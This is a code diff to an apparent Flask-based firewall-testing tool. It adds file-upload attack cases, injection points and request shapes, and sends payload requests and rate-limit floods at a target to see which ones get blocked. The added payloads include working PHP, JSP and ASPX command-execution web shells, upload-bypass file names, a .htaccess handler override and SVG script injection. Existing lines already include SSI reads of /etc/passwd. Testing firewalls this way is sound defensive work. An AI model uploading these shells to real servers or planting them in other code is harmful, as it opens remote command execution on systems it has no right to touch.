@@ -7,6 +7,7 @@ from concurrent.futures import ThreadPoolExecutor
 from flask import Flask, render_template, request, jsonify, Response
 import requests as http_requests
 from requests.structures import CaseInsensitiveDict
+from xml.sax.saxutils import escape as escape_xml
 
 app = Flask(__name__)
 
@@ -24,6 +25,36 @@ WAF_BLOCK_PAGE_SIGNATURES = (
 )
 
 RATE_LIMIT_CONCURRENCY = 10
+
+INJECTION_POINTS = ("body-param", "json", "xml", "file", "url-param",
+                    "header", "cookie", "url-path")
+
+# Injection points whose values applications URL-decode
+URL_ENCODED_POINTS = ("body-param", "url-param", "url-path", "cookie")
+
+PHP_SHELL = '<?php system($_GET["cmd"]); ?>'
+
+# Uploaded files: name -> (declared content type, content)
+UPLOAD_FILES = {
+    "shell.php": ("image/png", PHP_SHELL),
+    "shell.pHp": ("application/octet-stream", PHP_SHELL),
+    "shell.phtml": ("application/octet-stream", PHP_SHELL),
+    "shell.php5": ("application/octet-stream", PHP_SHELL),
+    "shell.phar": ("application/octet-stream", PHP_SHELL),
+    "shell.php.jpg": ("image/jpeg", PHP_SHELL),
+    "shell.jpg.php": ("image/jpeg", "GIF89a" + PHP_SHELL),
+    "shell.php%00.jpg": ("image/jpeg", PHP_SHELL),
+    "shell.php;.jpg": ("image/jpeg", PHP_SHELL),
+    "../../shell.php": ("image/jpeg", PHP_SHELL),
+    "shell.jsp": ("application/octet-stream",
+                  '<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>'),
+    "shell.aspx": ("application/octet-stream",
+                   '<%@ Page Language="C#" %><% System.Diagnostics.Process.Start(Request["cmd"]); %>'),
+    ".htaccess": ("text/plain", "AddType application/x-httpd-php .jpg"),
+    "image.svg": ("image/svg+xml",
+                  '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>'),
+    "hello.txt": ("text/plain", "hello"),  # harmless baseline
+}
 
 ATTACK_PAYLOADS = {
     "SQLi": [
@@ -150,6 +181,7 @@ ATTACK_PAYLOADS = {
         '<!--#exec cmd="dir" -->',
         '<!--#include virtual="/etc/passwd" -->',
     ],
+    "File Upload": [name for name in UPLOAD_FILES if name != "hello.txt"],
     "Mail Injection": [
         "\\r\\nV100 CAPABILITY\\r\\nV101 FETCH 4791",
         "\\r\\nQUIT\\r\\n",
@@ -398,6 +430,7 @@ AWS_RULE_GROUP_MAP = {
     "CRLF": "General CRLF",
     "SSI": "General SSI",
     "Mail Injection": "General Mail Injection",
+    "File Upload": "General File Upload",
     "Legit-Names": "Legitimate: Names",
     "Legit-Text": "Legitimate: Text",
     "Legit-Technical": "Legitimate: Technical Text",
@@ -407,6 +440,9 @@ AWS_RULE_GROUP_MAP = {
 
 # Categories sent in a dedicated request shape instead of the injection point
 REQUEST_SHAPES = {
+    "XXE": "xml-body",
+    "File Upload": "upload",
+    "WP-ShellUpload": "upload",
     "AWS-BotControl-UA": "UA",
     "WP-Enumeration": "path",
     "WP-PathTraversal": "path",
@@ -418,6 +454,8 @@ REQUEST_SHAPES = {
 # Harmless counterpart of each request shape
 BASELINE_PAYLOADS = {
     "param": "hello",
+    "xml-body": "<root>hello</root>",
+    "upload": "hello.txt",
     "UA": BROWSER_USER_AGENT,
     "path": "/waf-tester-baseline",
     "xml": '<?xml version="1.0"?><methodCall><methodName>demo.sayHello</methodName><params></params></methodCall>',
@@ -562,7 +600,15 @@ def escape_delimiters(payload, delimiters):
     return "".join(f"%{ord(c):02X}" if c in delimiters else c for c in payload)
 
 
-def prepare_request(target_url, injection_point, encoded_payload, custom_headers, is_bot_ua=False):
+def multipart_file(filename, content_type, content):
+    boundary = "----WafTesterFormBoundary7MA4YWxkTrZu0gW"
+    body = (f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="{filename}"\r\n'
+            f"Content-Type: {content_type}\r\n\r\n{content}\r\n--{boundary}--\r\n")
+    return f"multipart/form-data; boundary={boundary}", body.encode()
+
+
+def prepare_request(target_url, injection_point, encoded_payload, custom_headers,
+                    is_bot_ua=False, encoding="plain"):
     headers = dict(custom_headers)
     url = target_url
     body = None
@@ -580,6 +626,17 @@ def prepare_request(target_url, injection_point, encoded_payload, custom_headers
         headers["X-Test"] = encoded_payload.encode()
     elif injection_point == "cookie":
         headers["Cookie"] = f"test={encoded_payload}".encode()
+    elif injection_point == "json":
+        headers["Content-Type"] = "application/json"
+        # \\uXXXX is JSON's own escape, so it must not be escaped again
+        value = (f'"{encoded_payload}"' if encoding == "unicode"
+                 else json.dumps(encoded_payload, ensure_ascii=False))
+        body = f'{{"test": {value}}}'.encode()
+    elif injection_point == "xml":
+        headers["Content-Type"] = "application/xml"
+        body = f"<root><test>{escape_xml(encoded_payload)}</test></root>".encode()
+    elif injection_point == "file":
+        headers["Content-Type"], body = multipart_file("test.txt", "text/plain", encoded_payload)
     else:
         headers["Content-Type"] = "application/x-www-form-urlencoded"
         body = f"test={escape_delimiters(encoded_payload, '&+')}"
@@ -593,6 +650,14 @@ def build_request(category, payload, encoding, target_url, injection_point, cust
     headers = dict(custom_headers)
     if shape == "path":
         return base + payload, headers, None, shape
+    if shape == "xml-body":
+        headers["Content-Type"] = "application/xml"
+        return target_url, headers, payload.encode(), shape
+    if shape == "upload":
+        filename = payload if payload in UPLOAD_FILES else "shell.php"
+        content_type, content = UPLOAD_FILES.get(payload, ("application/x-php", payload))
+        headers["Content-Type"], body = multipart_file(filename, content_type, content)
+        return target_url, headers, body, shape
     if shape == "xml":
         headers["Content-Type"] = "text/xml"
         return base + "/xmlrpc.php", headers, payload, shape
@@ -602,8 +667,13 @@ def build_request(category, payload, encoding, target_url, injection_point, cust
     if shape == "UA":
         return (*prepare_request(target_url, injection_point, payload,
                                  custom_headers, is_bot_ua=True), shape)
+    if (category == "NoSQL Injection" and injection_point == "json"
+            and encoding == "plain" and payload.startswith("{")):
+        # Operators such as {"$ne": 1} only work as an object, not as a string
+        headers["Content-Type"] = "application/json"
+        return target_url, headers, f'{{"test": {payload}}}'.encode(), "object"
     return (*prepare_request(target_url, injection_point, encode_payload(payload, encoding),
-                             custom_headers), encoding)
+                             custom_headers, encoding=encoding), encoding)
 
 
 @app.route("/")
@@ -730,7 +800,8 @@ def run_single_test():
 
     encoded_payload = encode_payload(payload, encoding)
     url, headers, body = prepare_request(target_url, injection_point,
-                                          encoded_payload, custom_headers)
+                                          encoded_payload, custom_headers,
+                                          encoding=encoding)
 
     result = send_request(url, method, headers, body, timeout)
     return jsonify(result)
@@ -749,33 +820,37 @@ def run_batch_test():
     timeout = data.get("timeout", 10)
     follow_redirects = data.get("follow_redirects", True)
 
-    def send(cat, payload, enc):
+    all_points = injection_point == "all"
+    points = INJECTION_POINTS if all_points else (injection_point,)
+
+    def send(cat, payload, enc, point):
         url, headers, body, sent_as = build_request(
-            cat, payload, enc, target_url, injection_point, custom_headers)
+            cat, payload, enc, target_url, point, custom_headers)
         return send_request(url, method, headers, body, timeout, follow_redirects), sent_as
 
     baselines = {}
 
-    def send_baseline(cat):
+    def send_baseline(cat, point):
         shape = REQUEST_SHAPES.get(cat, "param")
-        return send(cat, BASELINE_PAYLOADS[shape], "plain")[0]
+        return send(cat, BASELINE_PAYLOADS[shape], "plain", point)[0]
 
-    def judge(cat, resp):
+    def judge(cat, point, resp):
         """A block that a harmless request also gets says nothing about the attack."""
-        baseline = baselines[REQUEST_SHAPES.get(cat, "param")]
+        baseline = baselines[REQUEST_SHAPES.get(cat, point)]
         if (resp["status"] == "blocked" == baseline["status"]
                 and resp["http_status"] == baseline["http_status"]):
             return {**resp, "status": "error",
                     "detail": f"harmless request also got HTTP {baseline['http_status']}"}
         return resp
 
-    def result_line(index, cat, payload, sent_as, resp):
+    def result_line(index, cat, point, payload, sent_as, resp):
         return json.dumps({
             "type": "result",
             "index": index,
             "category": cat,
             "payload": payload[:200],
             "encoding": sent_as,
+            "injection_point": "" if cat in REQUEST_SHAPES else point,
             "status": resp["status"],
             "http_status": resp["http_status"],
             "time": resp["time"],
@@ -788,52 +863,67 @@ def run_batch_test():
         # Legitimate requests go first, before the attacks can get this IP banned
         ordered = sorted((c for c in categories if c != "AWS-RateLimit"),
                          key=lambda c: c not in LEGIT_PAYLOADS)
-        # Clients send legitimate values properly encoded, so once is enough
-        legit_encodings = ["plain" if injection_point == "header" else "url"]
-        jobs = [(cat, payload, enc)
+
+        def encodings_for(cat, point):
+            url_decoded = point in URL_ENCODED_POINTS
+            # Clients send legitimate values properly encoded, so once is enough
+            if cat in LEGIT_PAYLOADS:
+                return ["url" if url_decoded else "plain"]
+            # Dedicated request shapes ignore the encoding, so send them once
+            if cat in REQUEST_SHAPES:
+                return ["plain"]
+            # A URL-encoded attack is harmless where nothing decodes it
+            if all_points and not url_decoded:
+                return [e for e in encodings if e not in ("url", "double-url")] or ["plain"]
+            return encodings
+
+        jobs = [(cat, point, payload, enc)
                 for cat in ordered
+                for point in (points[:1] if cat in REQUEST_SHAPES else points)
                 for payload in ALL_PAYLOADS.get(cat, [])
-                for enc in (legit_encodings if cat in LEGIT_PAYLOADS else encodings)]
+                for enc in encodings_for(cat, point)]
         rate_limit_count = 0
         if "AWS-RateLimit" in categories:
             rate_limit_count = data.get("rate_limit_count", 2200)
 
         yield json.dumps({"type": "start", "total": len(jobs) + rate_limit_count}) + "\n"
 
-        for index, (cat, payload, enc) in enumerate(jobs, start=1):
-            shape = REQUEST_SHAPES.get(cat, "param")
-            if shape not in baselines:
-                baseline = baselines[shape] = send_baseline(cat)
+        senders = {}
+        for index, (cat, point, payload, enc) in enumerate(jobs, start=1):
+            key = REQUEST_SHAPES.get(cat, point)
+            if key not in baselines:
+                senders[key] = (cat, point)
+                baseline = baselines[key] = send_baseline(cat, point)
                 if baseline["status"] == "blocked":
                     yield json.dumps({
                         "type": "warning",
-                        "message": f"{cat}: a harmless request is already rejected (HTTP "
+                        "message": f"{key}: a harmless request is already rejected (HTTP "
                                    f"{baseline['http_status']}), so matching responses are "
                                    "reported as Error.",
                     }) + "\n"
-            resp, sent_as = send(cat, payload, enc)
-            yield result_line(index, cat, payload, sent_as, judge(cat, resp))
+            resp, sent_as = send(cat, payload, enc, point)
+            yield result_line(index, cat, point, payload, sent_as, judge(cat, point, resp))
 
             if delay_ms > 0:
                 time.sleep(delay_ms / 1000.0)
 
-        for shape, baseline in baselines.items():
-            cat = next(c for c in ordered if REQUEST_SHAPES.get(c, "param") == shape)
-            if (baseline["status"] == "passed"
-                    and send_baseline(cat)["status"] == "blocked"):
-                yield json.dumps({
-                    "type": "warning",
-                    "message": f"{cat}: harmless requests became blocked during the test (IP ban "
-                               "or rate limit?), so the block rate may be overstated.",
-                }) + "\n"
+        newly_blocked = [key for key, sender in senders.items()
+                         if baselines[key]["status"] == "passed"
+                         and send_baseline(*sender)["status"] == "blocked"]
+        if newly_blocked:
+            yield json.dumps({
+                "type": "warning",
+                "message": f"{', '.join(newly_blocked)}: harmless requests became blocked during "
+                           "the test (IP ban or rate limit?), so the block rate may be overstated.",
+            }) + "\n"
 
         index = len(jobs)
         if rate_limit_count > 0:
             rate_delay = data.get("rate_limit_delay", 50)
-            if "param" not in baselines:
-                baselines["param"] = send_baseline("AWS-RateLimit")
-            url, headers, body = prepare_request(
-                target_url, injection_point, "", custom_headers)
+            point = points[0]
+            if point not in baselines:
+                baselines[point] = send_baseline("AWS-RateLimit", point)
+            url, headers, body = prepare_request(target_url, point, "", custom_headers)
             # Sent in parallel: one at a time is often too slow to exceed the
             # threshold within the WAF's evaluation window.
             with ThreadPoolExecutor(RATE_LIMIT_CONCURRENCY) as pool:
@@ -845,8 +935,8 @@ def run_batch_test():
                         range(size))
                     for i, resp in enumerate(responses, start=sent + 1):
                         index += 1
-                        yield result_line(index, "AWS-RateLimit", f"Request #{i}", "none",
-                                          judge("AWS-RateLimit", resp))
+                        yield result_line(index, "AWS-RateLimit", point, f"Request #{i}", "none",
+                                          judge("AWS-RateLimit", point, resp))
                     if rate_delay > 0:
                         time.sleep(rate_delay / 1000.0)
 
